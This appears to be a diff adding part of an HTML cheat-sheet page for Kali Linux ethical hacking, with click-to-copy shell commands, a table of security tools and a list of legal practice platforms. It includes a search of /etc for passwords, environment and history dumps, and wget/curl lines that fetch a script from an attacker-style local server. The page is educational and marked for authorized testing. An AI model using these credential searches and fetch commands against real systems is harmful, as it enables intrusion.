+      <h2>LINUX ESSENTIALS FOR HACKERS</h2>
+      <div class="section-line"></div>
+    </div>
+    <div class="cards-grid">
+
+      <div class="card">
+        <div class="card-title">FILE SYSTEM</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ls <span class="flag">-la</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>find <span class="flag">/ -name "*.conf" 2&gt;/dev/null</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>grep <span class="flag">-r "password" /etc/ 2&gt;/dev/null</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>cat <span class="flag">/etc/hosts</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>chmod <span class="flag">+x script.sh</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>chown <span class="flag">root:root file</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">PROCESS & SYSTEM</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>ps <span class="flag">aux</span>
+          <span class="comment"># All running processes</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>top
+          <span class="comment"># Live process monitor</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>uname <span class="flag">-a</span>
+          <span class="comment"># Kernel version</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>id
+          <span class="comment"># Current user & groups</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>history
+          <span class="comment"># Command history</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>env
+          <span class="comment"># Environment variables</span>
+        </div>
+      </div>
+
+      <div class="card">
+        <div class="card-title">FILE TRANSFER</div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>wget <span class="flag">http://192.168.1.5:8000/file.sh</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>curl <span class="flag">http://192.168.1.5:8000/file.sh -o file.sh</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>python3 <span class="flag">-m http.server 8000</span>
+          <span class="comment"># Host a file server</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>scp <span class="flag">file.txt user@192.168.1.10:/tmp/</span>
+        </div>
+        <div class="cmd-block" onclick="copyCmd(this)">
+          <span class="copy-hint">click to copy</span>
+          <span class="prompt">$ </span>rsync <span class="flag">-avz file.txt user@192.168.1.10:/tmp/</span>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <!-- TOOLS LIST -->
+  <section class="section" id="tools">
+    <div class="section-header">
+      <span class="section-icon">🧰</span>
+      <h2>KALI LINUX TOOL REFERENCE</h2>
+      <div class="section-line"></div>
+    </div>
+
+    <table class="ref-table">
+      <thead>
+        <tr>
+          <th>TOOL</th>
+          <th>CATEGORY</th>
+          <th>DESCRIPTION</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr><td>nmap</td><td>Scanning</td><td>Network discovery and security auditing</td></tr>
+        <tr><td>metasploit</td><td>Exploitation</td><td>Penetration testing framework</td></tr>
+        <tr><td>burpsuite</td><td>Web Testing</td><td>Web application security testing platform</td></tr>
+        <tr><td>wireshark</td><td>Traffic Analysis</td><td>Network protocol analyzer</td></tr>
+        <tr><td>aircrack-ng</td><td>Wireless</td><td>802.11 WEP/WPA network cracking</td></tr>
+        <tr><td>john</td><td>Password</td><td>Password cracker (CPU-based)</td></tr>
+        <tr><td>hashcat</td><td>Password</td><td>Password cracker (GPU-accelerated)</td></tr>
+        <tr><td>sqlmap</td><td>Web Testing</td><td>Automated SQL injection tool</td></tr>
+        <tr><td>hydra</td><td>Password</td><td>Online password brute force tool</td></tr>
+        <tr><td>nikto</td><td>Web Testing</td><td>Web server vulnerability scanner</td></tr>
+        <tr><td>gobuster</td><td>Web Testing</td><td>Directory/file/DNS brute forcer</td></tr>
+        <tr><td>ffuf</td><td>Web Testing</td><td>Fast web fuzzer</td></tr>
+        <tr><td>netcat</td><td>Network</td><td>TCP/UDP Swiss army knife</td></tr>
+        <tr><td>tcpdump</td><td>Traffic Analysis</td><td>Command-line packet analyzer</td></tr>
+        <tr><td>volatility</td><td>Forensics</td><td>Memory forensics framework</td></tr>
+        <tr><td>autopsy</td><td>Forensics</td><td>Digital forensics platform</td></tr>
+        <tr><td>maltego</td><td>OSINT</td><td>Visual link analysis and OSINT</td></tr>
+        <tr><td>theHarvester</td><td>OSINT</td><td>Email, hostname, domain harvester</td></tr>
+        <tr><td>recon-ng</td><td>OSINT</td><td>Open source intelligence framework</td></tr>
+        <tr><td>subfinder</td><td>Recon</td><td>Subdomain discovery tool</td></tr>
+        <tr><td>amass</td><td>Recon</td><td>Attack surface mapping</td></tr>
+        <tr><td>crackmapexec</td><td>Post-Exploit</td><td>Active Directory Swiss army knife</td></tr>
+        <tr><td>impacket</td><td>Post-Exploit</td><td>Python classes for network protocols</td></tr>
+        <tr><td>evil-winrm</td><td>Post-Exploit</td><td>Windows Remote Management shell</td></tr>
+        <tr><td>bloodhound</td><td>Post-Exploit</td><td>Active Directory attack path mapping</td></tr>
+        <tr><td>mimikatz</td><td>Post-Exploit</td><td>Windows credential extraction</td></tr>
+        <tr><td>linpeas</td><td>Post-Exploit</td><td>Linux privilege escalation checker</td></tr>
+        <tr><td>winpeas</td><td>Post-Exploit</td><td>Windows privilege escalation checker</td></tr>
+        <tr><td>enum4linux</td><td>Enumeration</td><td>SMB/Samba enumeration tool</td></tr>
+        <tr><td>lynis</td><td>Audit</td><td>Security auditing tool for Linux</td></tr>
+        <tr><td>openvas</td><td>Vuln Scan</td><td>Full-featured vulnerability scanner</td></tr>
+        <tr><td>wpscan</td><td>Web Testing</td><td>WordPress vulnerability scanner</td></tr>
+        <tr><td>dirsearch</td><td>Web Testing</td><td>Web path discovery tool</td></tr>
+        <tr><td>responder</td><td>Network</td><td>LLMNR/NBT-NS poisoner</td></tr>
+        <tr><td>proxychains</td><td>Anonymity</td><td>Proxy chaining tool</td></tr>
+        <tr><td>tor</td><td>Anonymity</td><td>Anonymous network routing</td></tr>
+        <tr><td>steghide</td><td>Forensics</td><td>Steganography embed/extract tool</td></tr>
+        <tr><td>binwalk</td><td>Forensics</td><td>Firmware analysis and extraction</td></tr>
+        <tr><td>exiftool</td><td>Forensics</td><td>Metadata reader/writer</td></tr>
+        <tr><td>wifite</td><td>Wireless</td><td>Automated wireless attack tool</td></tr>
+      </tbody>
+    </table>
+
+    <div style="margin-top:30px;">
+      <div class="info-box">
+        <h3>🎯 PRACTICE PLATFORMS (LEGAL & FREE)</h3>
+        <p>
+          <strong style="color:var(--accent)">TryHackMe</strong> — Beginner-friendly guided rooms and learning paths.<br>
+          <strong style="color:var(--accent)">Hack The Box</strong> — Real-world labs and CTF-style machines.<br>
+          <strong style="color:var(--accent)">PortSwigger Web Security Academy</strong> — Free web hacking training by Burp Suite creators.<br>
+          <strong style="color:var(--accent)">VulnHub</strong> — Downloadable vulnerable VMs for offline practice.<br>
+          <strong style="color:var(--accent)">PicoCTF</strong> — CTF competitions for beginners.<br>
+          <strong style="color:var(--accent)">OWASP WebGoat</strong> — Deliberately insecure web app for learning.
+        </p>
+      </div>
+    </div>
+  </section>
+
+</main>
+
+<footer>
+  <p>⚡ KALI LINUX ETHICAL HACKING REFERENCE &nbsp;|&nbsp; <span>FOR AUTHORIZED TESTING ONLY</span> &nbsp;|&nbsp; USE RESPONSIBLY ⚡</p>
+  <p style="margin-top:8px; font-size:0.65rem;">💀 WITH GREAT POWER COMES GREAT RESPONSIBILITY 💀</p>
+</footer>
+
+<script>
+  function copyCmd(el) {
+    const text = el.innerText.replace(/click to copy/gi, '').replace(/^\$\s/, '').replace(/^msf >\s/, '').replace(/^meterpreter >\s/, '').replace(/^C:\\>\s/, '').trim();
+
+    const showToast = () => {
+      const toast = document.getElementById('toast');
+      toast.classList.add('show');
+      setTimeout(() => toast.classList.remove('show'), 2000);
+    };
+
+    if (navigator.clipboard && window.isSecureContext) {
+      navigator.clipboard.writeText(text).then(showToast);
+    } else {
+      // Fallback for local files
+      const ta = document.createElement('textarea');
+      ta.value = text;
+      ta.style.position = 'fixed';
+      ta.style.opacity = '0';
+      document.body.appendChild(ta);
+      ta.focus();
+      ta.select();
+      try {
+        document.execCommand('copy');
+        showToast();
+      } catch(e) {}
+      document.body.removeChild(ta);
+    }
+  }
+
+  // Intersection observer for staggered section animations
+  const sections = document.querySelectorAll('.section');
+  const obs = new IntersectionObserver((entries) => {
+    entries.forEach(e => {
+      if (e.isIntersecting) {
+        e.target.style.animationPlayState = 'running';
+      }
+    });
+  }, { threshold: 0.05 });
+
+  sections.forEach(s => {
+    s.style.animationPlayState = 'paused';
+    obs.observe(s);
+  });
+</script>
+
+</body>
+</html>
